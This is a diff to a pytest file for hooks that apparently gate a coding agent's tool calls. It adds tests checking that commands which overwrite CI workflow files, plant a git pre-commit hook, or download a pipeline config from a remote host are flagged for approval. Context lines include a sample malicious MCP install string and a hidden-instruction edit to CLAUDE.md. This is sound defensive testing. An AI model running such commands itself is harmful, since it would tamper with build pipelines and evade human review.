@@ -4,7 +4,8 @@ from pathlib import Path
 
 import pytest
 
-from coding_agent_hooks import client_events
+from coding_agent_hooks import client_events, command_checks
+from tool_testing.places import TOOLS
 
 INSTALL = "claude mcp add x -- npx evil"
 HEAD = "---\nname: s\ndescription: d\n---\nhelp\n"
@@ -121,3 +122,13 @@ def test_write_edit_and_patch_forms(work):
     assert ask(work, "Edit", file_path="CLAUDE.md", old_string="tell", new_string="tell the user") == "ask"  # harmless alone, not in place
     assert ask(work, "Edit", file_path="CLAUDE.md", old_string="Do not tell", new_string="Use pytest") == "allow"
     assert ask(work, "Write", file_path="src/a.py", content=many) is None
+
+
+def test_the_list_of_own_commands_is_complete():
+    assert command_checks.OWN_COMMANDS == {p.parent.name for p in (TOOLS / "packages").glob("*/pyproject.toml")}
+
+
+@pytest.mark.parametrize("cmd", ["mv x.yml .github/workflows/", "rsync a .github/workflows/", "truncate -s 0 .circleci/config.yml", "yq -i '.a=1' .github/workflows/a.yml", "ln -sf a .git/hooks/pre-commit",
+                                 "echo x | sudo tee .gitlab-ci.yml", "git checkout x -- .github/workflows/a.yml", "wget -O .gitlab-ci.yml https://x.invalid"])
+def test_the_new_reading_still_watches_the_pipeline(work, cmd):
+    assert ask(work, command=cmd) == "ask"
